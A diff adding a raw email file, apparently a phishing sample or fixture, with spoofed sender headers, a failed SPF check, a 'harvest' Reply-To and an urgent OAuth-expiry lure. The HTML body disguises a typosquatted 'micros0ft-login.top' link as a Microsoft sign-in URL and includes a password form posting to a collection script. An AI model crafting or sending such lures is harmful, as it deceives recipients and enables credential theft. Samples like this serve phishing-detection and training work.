@@ -1,0 +1,23 @@
+Received: from mx.acme-example.com (mx.acme-example.com [52.101.1.10]) by mbx.acme-example.com with ESMTPS; Wed, 26 Mar 2025 10:27:20 +0000
+Received: from cloudfare.com (146.70.41.164) by mx.acme-example.com (10.0.0.5) with ESMTP; Wed, 26 Mar 2025 10:27:08 +0000
+Authentication-Results: mx.acme-example.com; spf=fail (sender IP is 146.70.41.164) smtp.mailfrom=partner-example.com; dkim=none (message not signed) header.d=none; dmarc=none action=none header.from=partner-example.com
+Received-SPF: Fail (mx.acme-example.com: domain of partner-example.com does not designate 146.70.41.164 as permitted sender)
+From: "IT | Automated" <derek@partner-example.com>
+To: victim@acme-example.com
+Reply-To: harvest@mailbox-example.tv
+Subject: ATTN - OAuth Access Expiry ID:CLRV3M06J3LQ
+Date: Wed, 26 Mar 2025 03:27:08 -0700
+Message-Id: <20250326032708@partner-example.com>
+X-Mailer: Microsoft Outlook, Build 11.5608.5606
+X-Priority: 1
+MIME-Version: 1.0
+Content-Type: multipart/alternative; boundary="----sinikael-?=_1-17429867416910.5899880378719862"
+
+------sinikael-?=_1-17429867416910.5899880378719862
+Content-Type: text/html; charset=utf-8
+
+<html><body><p>Your OAuth access expires today. Verify your account immediately to avoid suspension.</p>
+<p>Sign in: <a href="http://micros0ft-login.top/auth?email=victim@acme-example.com">https://login.microsoftonline.com</a></p>
+<form action="http://collect.micros0ft-login.top/p.php"><input type="password" name="pw"></form>
+<a href="https://bit.ly/3xYzAbC">backup link</a></body></html>
+------sinikael-?=_1-17429867416910.5899880378719862--
